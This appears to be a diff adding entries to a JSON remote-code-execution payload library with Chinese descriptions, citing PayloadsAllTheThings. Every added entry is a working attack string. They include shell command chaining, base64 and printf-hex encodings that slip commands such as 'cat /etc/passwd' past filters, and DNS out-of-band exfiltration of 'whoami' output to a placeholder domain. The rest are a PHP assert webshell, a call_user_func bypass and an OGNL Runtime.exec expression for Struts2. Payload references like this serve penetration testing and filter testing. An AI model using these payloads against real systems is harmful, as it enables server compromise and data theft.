@@ -179,6 +179,111 @@
       "vars": [],
       "risk": "attack",
       "source": "公开漏洞分析 / Struts2 S2-045 等"
+    },
+    {
+      "id": "rce-or-true",
+      "title": "逻辑或执行",
+      "category": "命令拼接",
+      "code": "|| whoami",
+      "desc": "前半段执行失败时才执行后半段，适合不确定原始命令是否成功的注入点。",
+      "tags": [
+        "rce",
+        "shell"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "rce-base64-decode",
+      "title": "Base64 解码执行",
+      "category": "绕过技巧",
+      "code": "echo d2hvYW1p|base64 -d|sh",
+      "desc": "命令以 Base64 传输，绕过分号、空格与关键字过滤；需目标存在 base64 与 sh。",
+      "tags": [
+        "rce",
+        "bypass",
+        "base64"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "rce-printf-hex",
+      "title": "printf 十六进制还原命令",
+      "category": "绕过技巧",
+      "code": "$(printf '\\x63\\x61\\x74\\x20\\x2f\\x65\\x74\\x63\\x2f\\x70\\x61\\x73\\x73\\x77\\x64')",
+      "desc": "用 printf 还原 cat /etc/passwd，绕过对明文字符串与空格的检测。",
+      "tags": [
+        "rce",
+        "bypass",
+        "printf"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "rce-blind-nslookup",
+      "title": "DNS 带外确认执行",
+      "category": "盲注带外",
+      "code": "; nslookup $(whoami).{{domain}}",
+      "desc": "把命令结果拼进 DNS 查询，出网只允许 DNS 时也能确认命令执行并回传短结果。",
+      "tags": [
+        "rce",
+        "blind",
+        "dns"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "rce-php-callback",
+      "title": "PHP 回调函数执行",
+      "category": "PHP 代码执行",
+      "code": "call_user_func('system','whoami');",
+      "desc": "通过回调函数间接调用被禁用的执行函数，常绕过只匹配 system( 的正则。",
+      "tags": [
+        "rce",
+        "php"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "rce-php-assert",
+      "title": "PHP assert 执行代码",
+      "category": "PHP 代码执行",
+      "code": "assert($_POST['c']);",
+      "desc": "PHP7 之前 assert 可执行任意代码，常作为 eval 的替代写法出现。",
+      "tags": [
+        "rce",
+        "php",
+        "assert"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "rce-ognl-static",
+      "title": "OGNL 静态方法调用",
+      "category": "Java 表达式",
+      "code": "@java.lang.Runtime@getRuntime().exec('id')",
+      "desc": "Struts2 等 OGNL 表达式场景，用 @类@方法 直接调用静态方法执行命令。",
+      "tags": [
+        "rce",
+        "java",
+        "ognl"
+      ],
+      "vars": [],
+      "risk": "danger",
+      "source": "PayloadsAllTheThings"
     }
   ]
 }
